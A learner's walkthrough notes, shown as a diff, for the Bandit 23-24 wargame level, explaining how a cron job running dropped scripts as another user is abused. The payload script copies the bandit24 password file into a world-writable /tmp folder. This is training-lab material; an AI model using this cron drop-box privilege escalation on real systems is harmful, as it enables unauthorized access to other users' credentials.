@@ -1,0 +1,153 @@
+Date: November 28, 2026.
+
+Bandit Level 23 - 24 Notes:
+
+Goal:
+	To obtain the password of the said level.
+
+The problem:
+	We cant access the password in the said folders directly for the permissions to read
+	is for the owner only
+
+The Given Data:
+	A program is running automatically at regular intervals from cron,
+        the time-based job scheduler. Look in /etc/cron.d/ for the configuration
+	and see what command is being executed.
+
+	NOTE: This level requires you to create your own first shell-script. 
+	This is a very big step and you should be proud of yourself when you beat this level!
+
+	NOTE 2: Keep in mind that your shell script is removed once executed, 
+	so you may want to keep a copy around…
+
+
+1. Objective & Vulnerability Overview
+
+• Target: Retrieve the bandit24 password stored in 
+	/etc/bandit_pass/bandit24 while logged in as bandit23.
+
+• Vulnerability: A scheduled cron job runs every minute as bandit24.
+	It executes /usr/bin/cronjob_bandit24.sh, which iterates through /var/spool/bandit24/foo, 
+	runs any script owned by bandit23 using bandit24's privileges, and deletes it immediately afterward.
+
+2. Step-by-Step Walkthrough
+
+    Step 1: Reconnaissance (/etc/cron.d)
+
+	Inspecting /etc/cron.d/cronjob_bandit24 revealed the background job 
+		running every minute as bandit24:
+	
+
+	bandit23@bandit:~$ cat /etc/cron.d/cronjob_bandit24
+	@reboot bandit24 /usr/bin/cronjob_bandit24.sh &> /dev/null
+	* * * * * bandit24 /usr/bin/cronjob_bandit24.sh &> /dev/null
+	Use code with caution.
+	Reading /usr/bin/cronjob_bandit24.sh showed the exact execution logic:
+	
+	#!/bin/bash
+
+	shopt -s nullglob
+
+	myname=$(whoami)
+
+	cd /var/spool/"$myname"/foo || exit 
+	echo "Executing and deleting all scripts in /var/spool/$myname/foo:"
+	for i in * .*;
+	do
+	    if [ "$i" != "." ] && [ "$i" != ".." ];
+	    then
+		echo "Handling $i"
+		owner="$(stat --format "%U" "./$i")"
+		if [ "${owner}" = "bandit23" ] && [ -f "$i" ]; then
+                    timeout -s 9 60 "./$i"
+		fi
+		rm -rf "./$i"
+	     fi
+	 done
+
+
+	Step 2: Preparing a Working Directory
+
+		Because /var/spool/bandit24/foo deletes every file after execution (rm -rf "./$i"),
+		    we created a safe working directory in /tmp and unlocked its permissions
+		    so bandit24 could traverse it and write our output file:
+
+
+		bandit23@bandit:~$ mktemp -d
+		/tmp/tmp.fphbnQcmEx
+		bandit23@bandit:~$ cd /tmp/tmp.fphbnQcmEx
+		bandit23@bandit:/tmp/tmp.fphbnQcmEx$ chmod 777 /tmp/tmp.fphbnQcmEx
+
+
+	Step 3: Writing & Enabling the Payload
+
+		We created script.sh using absolute paths
+	            (/etc/... and /tmp/...) to copy the password out of /etc/bandit_pass/bandit24
+	            into a file inside our temporary folder:
+
+
+		bandit23@bandit:/tmp/tmp.fphbnQcmEx$ cat script.sh
+		#!/usr/bin/bash
+
+		cat /etc/bandit_pass/bandit24 > /tmp/tmp.fphbnQcmEx/mypass.txt
+
+		Then we made the script executable so timeout -s 9 60 "./$i" could run it directly:
+
+		bandit23@bandit:/tmp/tmp.fphbnQcmEx$ chmod 777 script.sh
+
+
+	Step 4: Triggering Execution & Retrieving the Flag
+
+		We copied script.sh into /var/spool/bandit24/foo, waited up to 60 seconds for the cron job to execute and clean up the drop-box, and read the generated mypass.txt:
+	
+		bandit23@bandit:/tmp/tmp.fphbnQcmEx$ cp script.sh /var/spool/bandit24/foo
+		bandit23@bandit:/tmp/tmp.fphbnQcmEx$ ls
+			mypass.txt  script.sh
+		bandit23@bandit:/tmp/tmp.fphbnQcmEx$ cat mypass.txt
+			password
+
+3. Troubleshooting & Key Takeaways
+
+	Roadblock:
+		./script.sh: Permission denied
+
+	Root Cause:
+		New files lack execute (+x) permissions by default,
+		and /var/spool/bandit24/foo is a blind drop-box (d-wx-wx---) 
+		where bandit23 cannot list or read files.
+
+	Resolution:
+		Ran chmod 777 script.sh in the terminal and let the cron 
+		job execute the copied script automatically.
+
+	Roadblock:
+		Empty mypass.txt (Path Issue)
+
+	Root Cause:
+		Writing > tmp/tmp.fphbnQcmEx/mypass.txt
+		without a leading / used a relative path inside
+		/var/spool/bandit24/foo/.
+
+	Resolution:
+		Added the leading / to use an absolute path (/tmp/tmp.fphbnQcmEx/mypass.txt)
+
+	Roadblock:
+		Empty mypass.txt (Folder Permissions)
+
+	Root Cause:
+		mktemp -d creates directories with 700 (drwx------) permissions,
+		blocking bandit24 from entering /tmp/tmp.fphbnQcmEx
+
+	Resolution:
+		Ran chmod 777 /tmp/tmp.fphbnQcmEx on the directory itself.
+
+	Roadblock:
+		Empty mypass.txt (File Ownership)
+
+	Root Cause:
+		Pre-creating mypass.txt with touch assigned ownership 
+		to bandit23 (-rw-rw-r--), preventing bandit24 from writing to it.
+
+	Resolution:
+		Deleted mypass.txt (rm mypass.txt) so bandit24 created the output
+		file itself with its own write permissions.
